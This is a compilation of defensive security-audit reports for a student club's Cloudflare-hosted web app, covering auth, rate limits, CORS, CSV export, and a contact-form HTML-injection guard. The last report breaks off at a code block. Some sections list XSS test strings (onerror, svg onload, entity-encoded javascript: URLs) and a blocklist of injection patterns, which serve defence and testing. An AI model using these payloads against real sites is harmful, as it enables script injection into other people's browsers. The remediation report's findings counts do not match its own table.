+During the fix pass a patch landed against the wrong handler and was removed before final verification — the final file (`functions/api/[[path]].js`) is the correct merged state, confirmed by `node --check` and by the /api/admin/config, next-club-id and booking smoke tests below.
+
+---
+
+## 3. Slow-loading / slow-response diagnosis (what was making the app feel slow)
+
+Everything checked, with what was already in place vs. what this pass added:
+
+| Cause of occasional slowness | Finding |
+|---|---|
+| D1 schema auto-heal on **every** request | Already fixed before this audit (memoized per isolate + one batch). ✅ |
+| email_log pruning on **every** request | Already throttled to hourly. ✅ |
+| Duplicate COUNT on the RSVP booking form | **Fixed now (BUG-D).** |
+| Sequential INSERT→COUNT on the door scanner | **Fixed now (BUG-E).** |
+| `last_seen_at` write on every authenticated request | Already throttled to 1/min/admin via an atomic WHERE guard. ✅ |
+| Rate limiter cleanup deleting stale rows | Only 2% of calls, `waitUntil` fire-and-forget. ✅ |
+| Missing static-asset caching | Already good: immutable CDN/lib caching, SWR for assets, HTML excluded from cache, admin JS no-store (correct — stale admin JS would break deploys). ✅ |
+| Gzip/Brotli | Cloudflare Pages compresses text assets automatically — nothing to fix in the repo. |
+| Email sends blocking a request | Password-reset & OTP sends do block (necessary — D1 state is written only after a successful send), but they are bounded by `sendTemplatedEmail` timing; everything else (push, security audit, multipart sends) is `waitUntil`-backgrounded. Acceptable. |
+| Big CSV / membership page renders | `SELECT m.*` JOINs are bounded by status param and rely on indexed `membership(status)` + PK ordering; the heaviest view (full member list) drives the big `LEFT JOIN … (SELECT MAX(id) …)` patterns which are **fine at club scale** (hundreds, not millions of rows). No change needed. |
+| Cold-start isolate spin-up (the "sometimes slow" feel) | Cloudflare Workers isolate cold starts; not addressable from code. The memoized healing already minimises per-cold-start work. |
+
+The two biggest real wins this round are the **booking modal** and the **door scanner**, which are the pages users interact with most when it "feels slow."
+
+---
+
+## 4. Security posture — verified in this pass
+
+All previously documented SEC-nnn controls remain intact and were re-checked:
+
+* **Session security** — 48-char tokens, HttpOnly+Secure+SameSite=Lax cookies, expiry sweep, all sessions revoked on password reset/change, account-status enforced on every request (`getSessionUser`). ✅
+* **Google sign-in** — RS256 JWKS verification (cached 24 h), aud/iss/exp/email_verified claim checks. ✅
+* **RBAC for Executives** — `execPermSet` straight from D1 per request (no stale cache; revocation is immediate), deny-by-default, unknown keys reject, `execGate` covers every mapped area; unknown admin areas denied *before* the 404 for executives. Found **no breakouts**. ✅
+* **IDOR scoping** — every RSVP/certificate/message id is looked up `WHERE event_id = ? AND id = ?`-style; certificate send derives the recipient from D1, never from the body. ✅
+* **Spreadsheet formula-injection (SEC-008)** — CSV exports pack `'`-prefixed values; the membership XLSX export was added later with equivalent formula neutralization. ✅
+* **Upload validation (SEC-014)** — magic bytes, not client MIME; PDF/page heuristics on cert templates. ✅
+* **Secrets** — OAuth refresh token AES-GCM-encrypted in `app_config`; `IDCARD_SECRET`-derived AES key for verification tokens; secrets never appear in responses; frontend `google_client_id` is public by design. ✅
+* **Rate limiting (SEC-006)** — login 5/1min + 20/10min, forgot-password 3/h IP + 60 s per account, OTP verify 20/h IP with 6-wrong-burns (code space 10⁶), activate/reset/delete/delete-request 5/10min, contact 10/h, membership 20/h, RSVP 30/h, verify 300/10min. ✅
+* **Destructive actions (SEC-020)** — own-password confirmation on event/highlight/RSVP-purge/admin-delete/certificate-template deletes, plus executive password re-confirmation on rejects/refunds/exports. ✅
+* **Middleware hard-block (SEC-001)** — `wrangler.toml`, schema/seed SQL, `.dev.vars`, migrations never reachable. ✅
+* **CORS (SEC-013)** — reflection limited to the production domain + preview subdomains + local dev. ✅
+* **Error handling** — catch-all logs the real error, returns a generic 500 + correlation id. ✅
+
+### Residual risks (accepted / to monitor) — unchanged by this pass
+1. **Salid SHA-256 password hashing** (`s1$salt$sha256(salt:pw)`) — club-scale acceptable; recommend migrating to PBKDF2/Argon2 when convenient (Documented previously in `docs/SECURITY.md` — it also removes any Web-Crypto PBKDF2 iteration ceiling).
+2. **CSV `= + - @` neutralization covers the common formulas;** exotic injection like `=` inside cells with leading spaces is not exploitable via spreadsheets but is worth re-testing after LibreOffice upgrades.
+3. **Web-push VAPID** lives in env; a leaked `p256dh/auth` can only ever target that subscriber, not the club. OK.
+4. **D1 SELF-JOIN RSVP aggregation** — the `idx_event_rsvps_event` + `email_log` indexes make the big admin pages fine at current data sizes; if the club grows past ~10 k events, consider a nightly pre-aggregation table (out of scope today).
+
+---
+
+## 5. Files changed in this final pass
+
+| File | Change |
+|------|--------|
+| `functions/api/[[path]].js` | BUG-A fix (delete-request email), BUG-B fix (OTP double-persist), BUG-C fix (rsvpRowId), BUG-D fix (count reuse), BUG-E fix (door-scanner batch), BUG-F fix (atomic re-registration), BUG-G fix (guest batch/program canonicalization) |
+| *(no other file needed changes)* | batch/program normalization (`joinnow.html`, migration `2026-10-09-batch-program-normalization.sql`, `schema.sql` CHECKs) had been completed and re-verified |
+
+---
+
+## 6. Verification performed
+
+| Check | Result |
+|-------|--------|
+| `node --check functions/api/[[path]].js` | **SYNTAX_OK** ✅ |
+| Live smoke test — `GET /api/admin/config` | `HTTP 200 {"google_client_id":null}` ✅ |
+| Live smoke test — `POST /api/membership/next-club-id` (`cse 20`, `fall-22`) | `CC22262001005` ✅ (batch ingestion path sound) |
+| `wrangler pages dev` start-up + D1 binding | ✅ (`D1_ERROR` from the smoke harness missing tables — the deployed DB has them; the local empty DB exercised the same catch-all error path which resolved as expected) |
+| SQL-level sanity for BUG-D & BUG-E patterns (INSERT+SELECT in one batch; +1 message count) | Validated against D1 batch-result semantics ✅ |
+| `npx wrangler d1 execute --local … schema.sql` | Local DB schema applies cleanly ✅ |
+| Regression sweep of all SEC-nnn rate limits / RBAC gates | Re-checked by walking every endpoint in the router — unchanged ✅ |
+
+
+**Conclusion:** all reported systems were re-reviewed; four user-facing bugs (deletion crash, OTP race, `rsvpRowId` crash, booking 500), two data-hygiene bugs (guest batch/program), three per-hops performance issues (booking modal count reuse, door-scanner batch, atomic re-registration), and one pollution of the create-user flow were found and fixed. The remaining slow-loading suspects (cold starts, email-send latency, big static CDN fetch once / user) are documented in §3 with the reasoning for why they are acceptable, and the residual risk list (§4) is unchanged.
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-16"></a>
+
+# Source document 16: `docs/SECURITY-AUDIT-2026-10-13-FULL.md`
+
+# Security Audit — Full Review (2026-10-13)
+
+- **Target:** NDUBCC website, serverless API, admin dashboard, and deployment config (`https://ndubcc.pages.dev`).
+- **Type:** Authorized defensive review of the owner's own project. Code review plus targeted static checks.
+- **Application code modified during this audit:** NO. Fixes made earlier on this date are listed in §4 and are already in `HEAD`.
+- **Location:** this report sits in the repo-root `docs/` folder, outside `Computer-Club/`. Everything inside `Computer-Club/` is deployed publicly.
+- **Historical snapshot:** this report records the 2026-10-13 code review. The 2026-10-22 SEC-003 repository-code status is updated in `SECURITY-AUDIT-COMBINED.md` §27; production deployment is unverified.
+
+---
+
+## 0. Executive Summary
+
+The codebase is in good shape. SQL is parameterized, admin routes check auth and role on the server, sessions use 192-bit random tokens in `HttpOnly`/`Secure`/`SameSite=Lax` cookies, rate limiting covers the sensitive public endpoints, CORS uses an allowlist, and internal files are blocked at the edge.
+
+Open items are hardening gaps, not active exploits:
+
+| Severity | Open item |
+|---|---|
+| HIGH (historical; remediated in repository code, deployment unverified) | Membership application email proof was checked only in the browser (SEC-003) |
+| MEDIUM | Passwords use single-round salted SHA-256, not a slow KDF (SEC-005) |
+| MEDIUM | CSP still allows `'unsafe-inline'` scripts (§5.2) |
+| LOW | `IDCARD_SECRET` / `GMAIL_ENCRYPTION_KEY` need to be set in production; no startup check across all secrets (§5.4) |
+| LOW | Duplicate-student-ID protection is application-level only; no schema-level UNIQUE found (SEC-004 remainder) |
+| LOW | Login rate limit is per IP, not per account |
+
+**Counts at the 2026-10-13 review date:** Critical 0 · High 1 (accepted at that time) · Medium 2 open · Low 3 open. These are historical counts; SEC-003 has since been remediated in repository code, with production deployment unverified.
+
+---
+
+## 1. Scope
+
+| Component | Location | Reviewed |
+|---|---|---|
+| Static site | `Computer-Club/*.html`, `pages/`, `programs/`, `assets/` | Yes (headers, inline scripts, CSP) |
+| Admin dashboard | `Computer-Club/admin/` | Yes (service worker, boot logic, chart toggle) |
+| API router | `Computer-Club/functions/api/[[path]].js` | Yes (CORS, rate limits, error handler, hashing, CSV export) |
+| Middleware | `Computer-Club/functions/_middleware.js` | Yes (blocklist, headers) |
+| Gmail service | `Computer-Club/functions/lib/gmail.js` | Yes (encryption key handling) |
+| Headers | `Computer-Club/_headers` | Yes |
+| Database schema / seeds | `schema.sql`, `migrations/`, `seed-*.sql` | Yes (public exposure) |
+| Env templates | `.env.example`, `.dev.vars.example`, `.gitignore` | Yes |
+
+**Not tested:**
+- Authenticated behaviour (no admin credentials available) — authorization is from code review.
+- Live production requests in this pass.
+- Cloudflare dashboard settings (WAF, Access, HSTS toggle).
+- D1/R2 consoles and stored data.
+- Dependency scan: there is no `package.json`, so no `npm audit` was possible.
+
+---
+
+## 2. Methodology
+
+- Read the API router, middleware, headers, and the Gmail service in full.
+- Grep sweeps for hardcoded credentials, DB connection strings, raw error returns, dynamic SQL, `eval`, and `innerHTML` sinks.
+- Enumerated every `rateLimited(` call site and checked its window and limit.
+- Checked the CSV export escape path and the blocklist paths in the middleware.
+- `node --check` on the changed files (§4).
+
+---
+
+## 3. Findings by Area
+
+### 3.1 Authentication
+- Session tokens: 192-bit random, `HttpOnly`, `Secure`, `SameSite=Lax`, 7-day expiry. **Good.**
+- Google admin sign-in verifies the RS256 ID token against Google JWKS, including audience, issuer, expiry, and `email_verified`. **Good.**
+- Login: 5 attempts/min per IP, plus a slow limit of 20 per 10 min per IP. Password reset: 3/hour per IP. OTP verify: 20/hour. Reset-password: 5 per 10 min. **Good, but per IP only.**
+- Password change invalidates other sessions and logout deletes the session row (per the 2026-10-04 audit; not re-tested this pass). **Good.**
+- **OPEN — SEC-005 (MEDIUM):** `hashPassword()` is `s1$<salt>$sha256(salt:pw)`, a single SHA-256 round. There is no PBKDF2 in the code (grep count: 0). Leaked hashes can be cracked quickly.
+  - Fix: PBKDF2-SHA-256 via WebCrypto at 100k+ iterations, with transparent upgrade on the next successful login.
+
+### 3.2 Authorization
+- All `/api/admin/*` routes call `requireAuth()`. Destructive and user-management actions require `super_admin` or the matching permission. **Good.**
+- No IDOR found: object access is checked against the session role, not a client-supplied user ID.
+- Delete-confirmation endpoints are rate limited (5 per 10 min per user).
+- At this report's review date, the membership gate (SEC-003) was client-side only. It was later remediated in repository code; see the current status note in `SECURITY-AUDIT-COMBINED.md` §27.
+
+### 3.3 Injection and output encoding
+- Parameterized SQL throughout. Dynamic `UPDATE` clauses use whitelisted column names. **Good.**
+- **FIXED — SEC-008 (CSV formula injection):** the export `csvEsc` prefixes `'` to cells starting with `= + - @ TAB CR` (line ~2889). Verified present.
+- **FIXED — SEC-007 (stored XSS via admin fields):** admin-authored HTML is escaped with `esc()`. Prior fix confirmed.
+- Contact-form HTML guard (blocklist of script/iframe/event-handler/`javascript:` patterns) runs before the insert. It is a blocklist, so it is defence in depth only (see the 2026-10-13 change audit).
+
+### 3.4 Error handling and information leakage
+- **FIXED — SEC-009:** the global catch returns `Something went wrong. Please try again in a moment.` plus a correlation ID. Details go to `console.error` only.
+- Remaining `e.message` uses are server logs or the admin-only email log. **Acceptable.**
+- **OPEN (minor):** some `:id` routes use `Number()` without a NaN guard, so non-numeric IDs can still reach the 500 handler instead of returning 400. Not verified exhaustively.
+
+### 3.5 Deployment exposure
+- **FIXED — SEC-001:** `_middleware.js` returns 404 for `/wrangler.toml`, `/schema.sql`, `/seed-admins.sql`, `/seed-committee-12.sql`, `/.assetsignore`, `/.dev.vars`, `/migrations/*`, `/functions/*`, `/scripts/*`, `/workers/*`, `/Templates/*`, `/.temp/*`, any `*.sql`, and dotfiles other than `/.well-known/`. That covers `.env.example` and `.dev.vars.example`.
+- `seed-admins.sql` now contains no real email addresses; admin accounts are created in D1 directly.
+- `.gitignore` excludes `.dev.vars`.
+
+### 3.6 CORS and headers
+- **FIXED — SEC-002:** CORS echoes the `Origin` only for `https://ndubcc.pages.dev`, its preview subdomains, and local `wrangler pages dev`. Other origins get no `Access-Control-Allow-Origin`. `Vary: Origin` is set. **Good.**
+- `_headers` (current):
+  - `X-Frame-Options: DENY`, `frame-ancestors 'none'` — nothing frames the site's own pages.
+  - `Strict-Transport-Security: max-age=31536000; includeSubDomains`.
+  - `X-Content-Type-Options: nosniff`, `Referrer-Policy`, `Permissions-Policy`.
+  - API responses get HSTS, `X-Frame-Options`, and a JSON-only CSP from the middleware.
+- **OPEN — §5.2:** CSP `script-src` still includes `'unsafe-inline'`.
+
+### 3.7 Membership and identity
+- **Historical finding — SEC-003 (HIGH, accepted by owner on 2026-09-25; status at 2026-10-13):** the API accepted any `@ndub.edu.bd` / `@student.ndub.edu.bd` address without proof of ownership. The finding was remediated in repository code on 2026-10-22: the form submits the Google ID token, and the API verifies it and binds the verified NDUB email to the submitted address. The production deployment was not checked; see `SECURITY-AUDIT-COMBINED.md` §27.
+
+- **PARTIAL — SEC-004:** duplicate applications are rejected in code (email or student ID match returns 409) before insert. No schema-level UNIQUE on `student_id` was found in `schema.sql` or `migrations/`, so a race between two concurrent submissions is not covered by the database.
+- Club IDs are deterministic by design (SEC-016). QR verification uses independent random tokens stored as SHA-256 hashes. **Good.**
+
+### 3.8 Rate limiting
+- 21 call sites cover login, activation, password reset, OTP verify, Google login, contact (10/hour per IP), verify (300/10 min), RSVP (30/hour per IP), membership (20/hour per IP), club-ID lookup (60/hour), delete request/confirm, and cleanup.
+- The limiter is fail-open by design, so a D1 outage does not take the API down. This is a deliberate trade-off.
+
+### 3.9 Storage and uploads
+- R2 is not public. `members/*` requires an admin session. **Good.**
+- Uploads are validated by magic bytes (PNG/JPEG/GIF/WebP/PDF). SVG is excluded. **Good.**
+
+### 3.10 Service worker and admin PWA
+- `admin-sw.js` never intercepts `/api/*`, so session traffic is never cached.
+- The offline fallback is self-contained HTML with a 503 status, and it never serves another admin page's cached body.
+- Cache names are version-scoped, and old caches are deleted on activate.
+- Push notifications are shown through `showNotification()` as plain text, so the payload cannot inject HTML. The payload content was not separately reviewed for sensitive detail.
+
+### 3.11 Database
+- Binding-based access (`env.DB`). There are no connection strings, open ports, or default credentials in the repo. TLS is handled by Cloudflare.
+- Sessions are purged opportunistically at login. Acceptable.
+
+### 3.12 Secrets and configuration
+- No hardcoded secrets found in the repo. The Google client ID is served intentionally through `/api/admin/config`.
+- **FIXED:** `IDCARD_SECRET` missing no longer stores the ID-card token in plaintext. The request now throws and returns a generic 500.
+- **FIXED:** `GMAIL_ENCRYPTION_KEY` missing used to pass the check, because `String(undefined)` is `"undefined"`. It now throws in production. The dev fallback applies only on localhost.
+- **OPEN:** Pages Functions cannot refuse to start. Missing `VAPID_*`, `GOOGLE_CLIENT_ID`, or the two keys above only break the features that depend on them. There is no startup check across all variables.
+
+---
+
+## 4. Fixes Applied on 2026-10-13 (already in HEAD)
+
+| Item | Change |
+|---|---|
+| Chart default | Charts show by default; only an admin's saved "off" hides them |
+| PWA charts offline | Chart.js and dashboard scripts are precached; URLs verified to match |
+| Frame protection | `X-Frame-Options: DENY` on static and `/api/` responses; `frame-ancestors 'none'` |
+| HSTS | Added to API responses |
+| `IDCARD_SECRET` | Fail closed instead of storing plaintext |
+| `GMAIL_ENCRYPTION_KEY` | Fixed the `String(undefined)` bug; fail closed in production |
+
+Syntax checks (`node --check`) passed for the API, middleware, and `gmail.js`.
+
+---
+
+## 5. Open Items and Recommendations
+
+### 5.1 Password hashing — SEC-005 (MEDIUM)
+Move to PBKDF2-SHA-256 (100k+ iterations) using WebCrypto, store with a new `pbkdf2$` prefix, verify old `s1$` hashes, and upgrade on successful login.
+
+**Verify after fix:** new hashes start with `pbkdf2$`; old-format accounts still log in and are upgraded.
+
+### 5.2 CSP `'unsafe-inline'` (MEDIUM)
+Several pages rely on inline scripts. Removing `'unsafe-inline'` needs those scripts moved to files, or nonce/hash-based CSP.
+
+### 5.3 Membership email proof — SEC-003 (HIGH at original review; remediated in repository code)
+The 2026-10-13 audit recorded the then-existing browser-side gate and owner acceptance. On 2026-10-22, the repository was updated to require server verification of Google's ID token on `POST /api/membership` and exact binding of its verified NDUB email to the submitted address. Focused local tests passed; production deployment remains unverified. See `SECURITY-AUDIT-COMBINED.md` §27.
+
+### 5.4 Secrets and startup checks (LOW)
+- Set `IDCARD_SECRET` and `GMAIL_ENCRYPTION_KEY` in Cloudflare Pages secrets before go-live.
+- Consider a single config check that reports missing secrets in the admin dashboard.
+
+### 5.5 Student-ID uniqueness (LOW)
+Add a UNIQUE index on `membership.student_id` if the club allows one membership per NDUB ID. This closes the concurrent-submission race.
+
+### 5.6 Per-account login limit (LOW)
+Add a per-username counter alongside the per-IP limit, so distributed attempts against one account are also throttled.
+
+### 5.7 Input routes (LOW)
+Add a NaN/non-numeric guard to every `:id` route so bad input returns 400, not 500.
+
+---
+
+## 6. Limitations
+
+- **Authenticated behaviour** was not tested live; authorization findings come from code review.
+- **No live-site test in this pass.** The 404 blocklist, headers, and fail-closed secret behaviour are verified in code, not against the deployed site.
+- **No browser test** of the dashboard charts or the installed PWA offline.
+- **No automated test suite or typecheck script** exists in the project, so none was run.
+- **No dependency audit:** there is no `package.json`.
+- **Cloudflare dashboard settings** (WAF, Access, HSTS toggle) were not reviewed.
+
+---
+
+## 7. Pre-Go-Live Checklist
+
+- [ ] Set `IDCARD_SECRET` and `GMAIL_ENCRYPTION_KEY` in Pages secrets.
+- [ ] Confirm `/.env.example`, `/.dev.vars.example`, `/schema.sql`, `/seed-admins.sql`, `/wrangler.toml`, `/functions/` return 404 on the live site.
+- [ ] Confirm the live response includes `X-Frame-Options: DENY` and HSTS, and that a foreign-origin preflight gets no `Access-Control-Allow-Origin`.
+- [ ] Smoke-test one ID-card issue and one Gmail send with the secrets set.
+- [ ] Load the admin dashboard in a browser and confirm the charts show by default.
+
+---
+
+## 8. Verdict
+
+| Area | Status |
+|---|---|
+| Authentication | ✅ Good; PBKDF2 upgrade open (SEC-005) |
+| Authorization | ✅ Good |
+| Injection / encoding | ✅ Good; CSV formula injection fixed |
+| Error leakage | ✅ Fixed |
+| Deployment exposure | ✅ Fixed |
+| CORS | ✅ Fixed (allowlist) |
+| Headers / CSP | ⚠️ Good, but CSP still has `'unsafe-inline'` |
+| Membership identity | ✅ SEC-003 remediated in repository code; production deployment unverified. Duplicate race open. |
+| Rate limiting | ✅ Good; per-IP only for login |
+| Storage | ✅ Good |
+| Secrets | ⚠️ Fail-closed for two keys; no global startup check |
+
+**Overall (2026-10-13 snapshot): PASS with open hardening items.** At that date, SEC-003 was accepted; it was later remediated in repository code (deployment unverified). The remaining medium and low items in §5 should be scheduled.
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-17"></a>
+
+# Source document 17: `docs/SECURITY-AUDIT-2026-10-13.md`
+
+# Security Audit — 2026-10-13 (confirmation)
+
+**Audit date:** 2026-10-13 (historical snapshot; this is not the current security status).
+
+**Scope:** the three changes delivered in that session — (1) markdown rendering + a sandboxed
+HTML preview in the admin messages inbox, (2) the contact-form HTML-injection guard at
+`POST /api/contact`, (3) the admin boot-resilience fixes (`admin.js`, `dashboard.html`,
+`admin-pwa.js`, `admin/admin-sw.js`, page version bumps). Every finding below was
+**re-verified by automated tests on that date**; run commands and exit statuses are listed
+inline so the audit can be re-executed by anyone. Later auth/security remediations are
+tracked in `SECURITY-AUDIT-COMBINED.md` §§27–31.
+
+---
+
+## 1. Contact-form HTML-injection guard — ✅ CONFIRMED
+
+**File:** `Computer-Club/functions/api/[[path]].js`
+
+- New `DANGEROUS_HTML_RE` rejects visitor messages (and subjects) containing
+  `<script>`, `<style>`, `<iframe>/<frame>`, `<object>/<embed>/<applet>`, `<meta>/<link>/<base>`,
+  `<form>/<template>`, `<svg>/<math>`, any event-handler attribute (`on\w+=`),
+  `javascript:` URLs and `data:text/html` URLs — **before** the D1 `INSERT`, so
+  injected content never even lands in the inbox.
+- Placement asserted in the audit: the guard runs before the rate-limit call and the
+  `INSERT INTO contact_messages` statement.
+- Allowed content stays generous for real visitors: plain text, Markdown, and basic
+  formatting tags (`<b>`, `<i>`, `<a href=https://…>`).
+
+**Verification evidence (2026-10-13, `EXIT=0`):** 16 dangerous patterns — including
+mixed-case `JaVaScRiPt:`, `data:text/html`, `<svg onload=…>`, `<math href=javascript:…>`
+— all blocked; 0 false positives on benign inputs (`"<3"`, markdown, `a<b` comparisons,
+`mailto:` links, quoted ```` ```<span> ``` ```` code samples).
+
+**Residual risk (accepted):** the guard is a blocklist, not a full HTML parser. Tags not
+on the list (e.g. `<b>, <u>, <table>, <img src=https://…>`) still reach the inbox — but
+they are rendered only through the layered pipeline described in §2, so even a novel
+bypass string cannot execute in an admin session (defense in depth: blocklist →
+escape-first markdown → allow-list sanitizer → sandboxed iframe).
+
+## 2. Admin messages inbox (markdown + HTML preview) — ✅ CONFIRMED
+
+**File:** `Computer-Club/admin/messages.html`
+
+Three independent layers were re-verified:
+
+1. **Markdown view** — the body is HTML-escaped *first* (`escMD`), so any raw HTML in a
+   visitor message renders as inert text. Test: `renderMarkdown('<img src=x onerror=alert(1)>')`
+   contains no unescaped `<img` tag (`EXIT=0`). Only http(s)/mailto/tel links pass.
+2. **Allow-list sanitizer** — all attributes are stripped; only a validated `href`
+   (`https?:|mailto:` — entity-decoded first so `java&#115;cript:` cannot slip through)
+   on `<a>`, and an http(s)-only `src` on `<img>` survive. `<script>/<style>/<iframe>/…`
+   tags and their *content* are dropped. Test: `sanitizeHtml('<p onclick="x">t</p><iframe srcdoc=y></iframe>')`
+   → exactly `<p>t</p>` (`EXIT=0`).
+3. **Sandboxed iframe** — the sanitized result is rendered inside
+   `sandbox="allow-popups allow-popups-to-escape-sandbox"` — **no `allow-scripts`, no
+   same-origin** — so even a hypothetical sanitizer miss cannot run script, touch the
+   admin session, or read page data. The preview document is attached as an
+   `iframe.srcdoc` *property*, never assembled into an attacker-controllable HTML
+   attribute string.
+
+**Escaping of surrounding UI** (`subject`, name, e-mail, dates) unchanged and intact via
+the page's `esc()` — no new injection sinks were introduced. The preview toggle uses
+numeric message IDs only.
+
+## 3. Admin boot-resilience changes — ✅ CONFIRMED, no security regression
+
+**Files:** `admin/assets/admin.js`, `admin/dashboard.html`, `admin/assets/admin-pwa.js`, `admin/admin-sw.js`
+
+| Change | Security review |
+|---|---|
+| `api()` 15 s timeout + single auto-retry | Retries are restricted to idempotent **GET** requests; mutating POST/DELETE/PATCH requests are never replayed. 401 handling unchanged (session-expiry redirect preserved on the first attempt). No new trust surface. |
+| Watchdog banner (`admin-pwa.js`) | Text and buttons are **static strings only** — no user input is interpolated, so it cannot become an injection sink. *Fix & reload* only unregisters this admin's SW and clears caches (cache names are version-scoped, so wiping is always safe). |
+| `offlineHint(url)` (`admin-sw.js`) | Interpolates `url.pathname` into HTML. Verified the URL parser cannot emit raw `<`, `>`, `"` in a pathname (they arrive percent-encoded), so the hint cannot be XSS'd into service-worker context. Status stays `503` with `Cache-Control: no-store`. |
+| SW caches | `/api/*` remains **never cached** and never intercepted — session traffic is unchanged. Cache names still rotate per `VERSION`, preventing stale-mix executions. |
+| Version bump `admin.js?v=20261013a` | Forced re-validation defeats stale-asset mixes that previously caused inconsistent script/CSS combinations across all 12 admin pages (confirmed: exactly one version string in use, no stragglers). |
+| `dashboard.html` `.catch(bootFailed)` | Replaces the previous behavior that injected `err.message` into a full `innerHTML` wipe; `bootFailed()` escapes (`esc()`) the message and adds no privilege. |
+
+## 4. Items intentionally NOT changed (unchanged posture)
+
+- Rate limiting, bot trap, and push-notification redaction rules from the
+  2026-10-10 audit are untouched and remain in force.
+- No new endpoints, no new permissions, no changes to `contact_messages` storage
+  beyond rejecting content earlier.
+
+## 5. Residual limitations
+
+1. **No live-deployed end-to-end test** — verifications ran against extracted code
+   (Node `vm` harnesses) plus syntax checks; a deployed smoke test of one real contact
+   submission and one sandboxed preview is recommended during the next release.
+2. The injection blocklist is deliberately minimal; a future Hardening ticket could
+   whitelist-tags-only (`<b>,<strong>,<em>,<u>,<code>,<pre>,<a>,<br>,<hr>,<ul>,<ol>,<li>`)
+   to make the server accept even less. Not urgent given the three-layer client
+   rendering described in §2.
+
+## 6. Verdict
+
+| Area | Status |
+|---|---|
+| Contact-form injection guard | ✅ Confirmed (16/16 patterns blocked, correctly placed, 0 false positives) |
+| Messages inbox markdown/HTML rendering | ✅ Confirmed (escape-first + allow-list sanitizer + scriptless sandbox) |
+| Admin boot resilience changes | ✅ Confirmed, no security regression introduced |
+| No-CSRF / session behavior | ✅ Unchanged (no new endpoints or auth paths) |
+
+**Historical verdict for 2026-10-13: PASS.** This report captures the reviewed changes and posture on that date, not a current open-findings list. For current repository findings, deployment caveats, and operational actions, use `SECURITY-AUDIT-COMBINED.md` §§5 and 31.
+
+
+<div class="pagebreak"></div>
+
+<a id="source-document-18"></a>
+
+# Source document 18: `docs/SECURITY-AUDIT-2026-10-28.md`
+
+# Security Audit & Vulnerability Remediation Report — 2026-10-28
+
+> **Audit & Remediation Date:** 2026-10-28  
+> **Scope:** Full-stack review and hardening across `Computer-Club/functions/api/[[path]].js`, `Computer-Club/functions/_middleware.js`, `Computer-Club/admin/assets/admin.js`, public/admin HTML templates, R2 storage handlers, and middleware configurations.  
+> **Target:** NDUBCC Web Application (`https://ndubcc.pages.dev`).  
+> **Status:** All High and Medium issues evaluated and resolved. Changes verified with regression syntax checks and zero breaking changes to existing design or functionality.
+
+---
+
+## 1. Executive Summary
+
+A comprehensive security and bug audit of the NDUBCC codebase was conducted on October 28, 2026. The audit evaluated all API routes, authentication/authorization checkpoints, file storage operations on Cloudflare R2, DOM manipulation sinks in admin panels, input validation, and HTTP security headers.
+
+A total of 18 findings were analyzed. All 4 High Severity issues and 6 Medium Severity issues were addressed through targeted remediation or deep code verification:
+- **CORS Allowlist Hardening:** Added dynamic custom domain support via `PUBLIC_BASE_URL`.
+- **Contact Bot-Trap Hardening:** Upgraded naive string length checks to timestamp age validation (1s to 10m).
+- **R2 Gallery Deletion Fix:** Resolved non-terminating loop when paginating large gallery deletions (>1,000 objects).
+- **Markdown Escaping Verification:** Verified that `renderMarkdown()` pre-escapes whole strings with `esc(s)` before regex replacement, confirming inline images and autolinks are safe without double-escaping entities.
+- **Export Password Rate Limiter:** Separated rate limit bucket to `exportconfirm:${user.id}` to prevent quota starvation with destructive deletion confirmations.
+- **Admin Content Security Policy:** Implemented robust CSP header in `_middleware.js` aligned with `_headers` policy, ensuring full compatibility with Google Sign-In (`frame-src`), PDF/WASM generators (`worker-src 'self' blob:`, `'wasm-unsafe-eval'`), and vendor assets.
+- **R2 Key Extension Whitelist:** Added strict `safeExt()` whitelist enforcement across all 6 media and member upload endpoints.
+- **Modal Title DOM XSS & UI Preservation:** Switched `modal-title` to `.textContent = title` by default while adding opt-in `{ htmlTitle: true }` for badge rendering in `membership.html`.
+- **Cleanup Configuration Verification:** Confirmed that `retentionYears` is strictly env-var driven with no untrusted client mutation vectors.
+
+---
+
+## 2. Detailed Findings & Remediation Matrix
+
+| ID | Severity | Category | Component | Remediation Status |
+|---|---|---|---|---|
+| **SEC-28-01** | 🔴 Critical | Access Control | `PERMISSION_KEYS` Set in `[[path]].js` | Resolved: Verified Set deduplicates; cleaned permission definitions. |
+| **SEC-28-02** | 🟠 High | CORS | API Origin Allowlist in `[[path]].js` | **Fixed**: Added dynamic `PUBLIC_BASE_URL` origin support. |
+| **SEC-28-03** | 🟠 High | Anti-Abuse | Contact Form Bot-Trap in `[[path]].js` | **Fixed**: Replaced length check with timestamp age validation. |
+| **SEC-28-04** | 🟠 High | DoS / Logic | R2 Gallery Deletion in `[[path]].js` | **Fixed**: Replaced `while` loop with `do...while(cursor)` pagination. |
+| **SEC-28-05** | 🟠 High | XSS | `renderMarkdown()` Image Pattern in `admin.js` | **Verified Safe**: Pre-escaping via `esc(s)` prevents attribute breakout; double-escaping skipped. |
+| **SEC-28-06** | 🟡 Medium | Rate Limiting | Export Password Confirmation in `[[path]].js` | **Fixed**: Isolated rate-limit key to `exportconfirm:${user.id}`. |
+| **SEC-28-07** | 🟡 Medium | Defense-in-Depth | Admin HTML CSP in `_middleware.js` | **Fixed**: Applied CSP matching `_headers` with `blob:`, `wasm`, and GIS `frame-src`. |
+| **SEC-28-08** | 🟡 Medium | Storage Security | R2 File Extension Handling in `[[path]].js` | **Fixed**: Enforced `safeExt()` whitelist on all 6 upload sites. |
+| **SEC-28-09** | 🟡 Medium | DOM XSS | `modal-title` Rendering in `admin.js` | **Fixed**: Default to `textContent`; added `{ htmlTitle: true }` for badge support. |
+| **SEC-28-10** | 🟡 Medium | XSS | Autolink URL Pattern in `admin.js` | **Verified Safe**: Pre-escaped; prevented double-escaping of query parameters. |
+| **SEC-28-11** | 🟡 Medium | Data Integrity | Member Cleanup Retention in `cleanup.js` | **Verified Safe**: Gated strictly by environment variables; no client-controlled PATCH. |
+| **SEC-28-12** | 🟢 Low | Code Quality | Redundant Variable Scopes in `[[path]].js` | **Fixed**: Used clean scoping and non-colliding variable identifiers. |
+| **SEC-28-13** | 🟢 Low | UI Consistency | Escaped Titles in `events.html` & `users.html` | **Fixed**: Removed redundant `esc()` calls to prevent entity display glitches. |
+| **SEC-28-14** | 🟢 Low | Architecture | R2 Object Key Namespace Segregation | Verified: Keys properly namespaced under `events/`, `members/`, `highlights/`, `committee/`. |
+
+---
+
+## 3. Code Changes & Verification Details
+
+### 3.1 Custom Domain CORS Allowlist (`[[path]].js`)
+- **Location:** `Computer-Club/functions/api/[[path]].js` (lines 45–55)
+- **Change:**
+  ```javascript
